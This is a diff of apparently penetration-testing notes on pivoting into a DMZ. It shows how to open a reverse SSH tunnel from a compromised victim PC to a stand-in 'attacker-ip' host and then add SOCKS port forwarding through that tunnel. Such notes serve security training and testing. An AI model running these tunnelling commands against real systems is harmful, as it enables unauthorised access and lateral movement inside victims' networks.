@@ -4,12 +4,12 @@
 * Attacker traffics ====> port 8080 of attacker =====> SSH reverse shell =======> auto-select port in victim PC (based on application protocol).
 
 ## Connect to DMZ networks via compromised DMZ PC
-**In victim DMZ PC**, to create reverse SSH tunnel from compromised DMZ PC to attacker PC
+**In victim DMZ PC**, to create reverse SSH tunnel from compromised DMZ PC (port 22) to attacker PC (port 2222)
 * `ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22`
 * Port 2222 is listening port in attacker
 * -f: To run in background
 * -N: Do not execute remote command. For port forwarding.
 * -R: Reverse
 
-Attacker can ssh to DMZ PC
-* ssh root@127.0.0.1:2222
+**In attacker PC**, to create dynamic port forwarding from port 8080 to SSH tunnel at port 2222
+* `ssh -f -N -D 127.0.0.1:8080 -p 2222 victim-DMZ-user@127.0.0.1`
